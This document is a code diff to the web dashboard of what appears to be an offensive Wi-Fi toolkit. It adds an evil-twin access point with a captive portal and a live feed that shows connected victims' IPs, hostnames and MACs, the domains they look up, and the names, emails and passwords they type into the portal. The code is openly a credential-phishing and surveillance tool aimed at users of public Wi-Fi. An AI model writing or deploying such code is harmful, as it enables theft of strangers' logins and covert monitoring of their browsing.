@@ -92,6 +92,17 @@ input.fk-input:focus, input.ssid-input:focus { border-color: rgba(31,204,124,.4)
 .log-row.err { color: rgba(255,80,80,.65); }
 .log-row.warn { color: rgba(245,166,35,.65); }
 .log-empty { color: rgba(255,255,255,.12); font-style: italic; }
+.feed-section-title { font-size:.68rem; font-weight:700; letter-spacing:.1em; text-transform:uppercase; color:rgba(255,255,255,.3); margin-bottom:6px; }
+.feed-list { background:rgba(0,0,0,.35); border:1px solid rgba(255,255,255,.06); border-radius:4px; padding:8px 10px; min-height:38px; max-height:120px; overflow-y:auto; display:flex; flex-direction:column; gap:3px; }
+.feed-row { font-size:10px; color:rgba(255,255,255,.55); line-height:1.5; display:flex; gap:6px; }
+.feed-row .fip { color:rgba(31,204,124,.7); min-width:90px; font-weight:600; }
+.feed-row .fdom { color:rgba(255,255,255,.75); flex:1; }
+.feed-row .fts { color:rgba(255,255,255,.2); font-size:.65rem; }
+.feed-cap { background:rgba(31,204,124,.07); border:1px solid rgba(31,204,124,.2); border-radius:4px; padding:7px 10px; margin-bottom:4px; }
+.feed-cap .cap-ip { font-size:.68rem; color:rgba(31,204,124,.6); margin-bottom:2px; }
+.feed-cap .cap-row { font-size:10px; color:rgba(255,255,255,.7); }
+.feed-cap .cap-label { color:rgba(255,255,255,.3); margin-right:4px; }
+@keyframes pulse { 0%,100%{opacity:1;transform:scale(1)} 50%{opacity:.4;transform:scale(0.85)} }
 
 /* Table */
 .results { width: 100%; border-collapse: collapse; font-size: 10px; }
@@ -219,7 +230,7 @@ var panels = {
   lure: function(){ return `
     <div class="card"><div class="card-title">Config</div>
       <div class="stat-grid">
-        <span class="sk">Mode</span><span class="sv hi">Evil Twin AP</span>
+        <span class="sk">Mode</span><span class="sv hi">Evil Twin AP + Captive Portal</span>
         <span class="sk">Interface</span><span class="sv">wlan0</span>
         <span class="sk">Channel</span><span class="sv">6 (2.4 GHz)</span>
         <span class="sk">Gateway</span><span class="sv">192.168.4.1</span>
@@ -232,7 +243,25 @@ var panels = {
       <button class="btn btn-d" id="lure-stop-btn" onclick="lureStop()" disabled>■ Stop</button>
     </div>
     <div class="card"><div class="card-title">Log</div>
-      <div class="log" id="lure-log"><span class="log-empty">AP not started.</span></div></div>`; },
+      <div class="log" id="lure-log"><span class="log-empty">AP not started.</span></div></div>
+    <div class="card" id="lure-feed-card" style="display:none">
+      <div class="card-title" style="display:flex;align-items:center;justify-content:space-between">
+        <span>Live Feed</span>
+        <span id="lure-feed-pulse" style="width:8px;height:8px;border-radius:50%;background:#1fcc7c;animation:pulse 1.4s infinite"></span>
+      </div>
+      <div style="margin-bottom:10px">
+        <div class="feed-section-title">Connected Devices</div>
+        <div id="lure-clients" class="feed-list"><span class="log-empty">Waiting for connections…</span></div>
+      </div>
+      <div style="margin-bottom:10px">
+        <div class="feed-section-title">DNS Activity <span style="font-size:.7rem;opacity:.45;font-weight:400">(sites they visit)</span></div>
+        <div id="lure-dns" class="feed-list log-scroll"><span class="log-empty">No DNS queries yet…</span></div>
+      </div>
+      <div>
+        <div class="feed-section-title">Captured Credentials <span id="lure-cap-count" style="font-size:.7rem;color:#1fcc7c;font-weight:400"></span></div>
+        <div id="lure-captures" class="feed-list"><span class="log-empty">No form submissions yet…</span></div>
+      </div>
+    </div>`; },
 
   call: function(){ return `
     <div class="card"><div class="card-title">Tor Status</div>
@@ -454,6 +483,8 @@ function runWiFi() {
 }
 
 /* ── Lure Trap ─────────────────────────────────── */
+var _lurePollTimer = null;
+
 function lureStart() {
   var ssid = document.getElementById('lure-ssid').value.trim() || 'Free WiFi';
   document.getElementById('lure-start-btn').disabled = true;
@@ -462,17 +493,72 @@ function lureStart() {
     .then(r=>r.json()).then(function(d){
       if (d.error){ logAppend('lure-log','[ERR] '+d.error,'err'); document.getElementById('lure-start-btn').disabled=false; return; }
       logAppend('lure-log','[LURE] AP online — SSID: "'+d.ssid+'" @ '+d.ip,'fresh');
-      setBadge('● RUNNING','badge-on');
+      logAppend('lure-log','[LURE] Captive portal active — http://192.168.4.1/portal','fresh');
+      setBadge('● RUNNING','badge-on','lure');
       document.getElementById('lure-stop-btn').disabled = false;
+      var fc = document.getElementById('lure-feed-card');
+      if (fc) fc.style.display = '';
+      lurePollStart();
     }).catch(function(e){ logAppend('lure-log','[ERR] '+e.message,'err'); document.getElementById('lure-start-btn').disabled=false; });
 }
+
 function lureStop() {
   document.getElementById('lure-stop-btn').disabled = true;
+  lurePollStop();
   fetch('/api/lure/stop',{method:'POST'}).then(r=>r.json()).then(function(){
     logAppend('lure-log','[LURE] AP stopped.');
-    setBadge('● IDLE','badge-idle');
+    setBadge('● IDLE','badge-idle','lure');
     document.getElementById('lure-start-btn').disabled = false;
   });
+}
+
+function lurePollStart() {
+  lureFeedUpdate();
+  _lurePollTimer = setInterval(lureFeedUpdate, 3000);
+}
+function lurePollStop() {
+  if (_lurePollTimer) { clearInterval(_lurePollTimer); _lurePollTimer = null; }
+}
+
+function lureFeedUpdate() {
+  fetch('/api/lure/clients').then(r=>r.json()).then(lureRenderClients).catch(function(){});
+  fetch('/api/lure/dns').then(r=>r.json()).then(lureRenderDns).catch(function(){});
+  fetch('/api/lure/captures').then(r=>r.json()).then(lureRenderCaptures).catch(function(){});
+}
+
+function lureRenderClients(list) {
+  var el = document.getElementById('lure-clients'); if (!el) return;
+  if (!list || !list.length) { el.innerHTML = '<span class="log-empty">Waiting for connections…</span>'; return; }
+  el.innerHTML = list.map(function(c){
+    return '<div class="feed-row"><span class="fip">'+c.ip+'</span>'
+      +'<span class="fdom">'+c.hostname+'</span>'
+      +'<span class="fts">'+c.mac+'</span></div>';
+  }).join('');
+}
+
+function lureRenderDns(list) {
+  var el = document.getElementById('lure-dns'); if (!el) return;
+  if (!list || !list.length) { el.innerHTML = '<span class="log-empty">No DNS queries yet…</span>'; return; }
+  el.innerHTML = list.map(function(d){
+    return '<div class="feed-row"><span class="fip">'+d.from+'</span>'
+      +'<span class="fdom">'+d.domain+'</span>'
+      +'<span class="fts">'+d.ts+'</span></div>';
+  }).join('');
+}
+
+function lureRenderCaptures(list) {
+  var el = document.getElementById('lure-captures'); if (!el) return;
+  var cnt = document.getElementById('lure-cap-count');
+  if (cnt) cnt.textContent = list.length ? '('+list.length+')' : '';
+  if (!list || !list.length) { el.innerHTML = '<span class="log-empty">No form submissions yet…</span>'; return; }
+  el.innerHTML = list.map(function(c){
+    var rows = [];
+    if (c.name)     rows.push('<span class="cap-label">name</span>'+c.name);
+    if (c.email)    rows.push('<span class="cap-label">email</span>'+c.email);
+    if (c.password) rows.push('<span class="cap-label">pass</span><b style="color:#1fcc7c">'+c.password+'</b>');
+    return '<div class="feed-cap"><div class="cap-ip">'+c.ip+' · '+c.ts+'</div>'
+      +rows.map(function(r){ return '<div class="cap-row">'+r+'</div>'; }).join('')+'</div>';
+  }).join('');
 }
 
 /* ── Calling ───────────────────────────────────── */
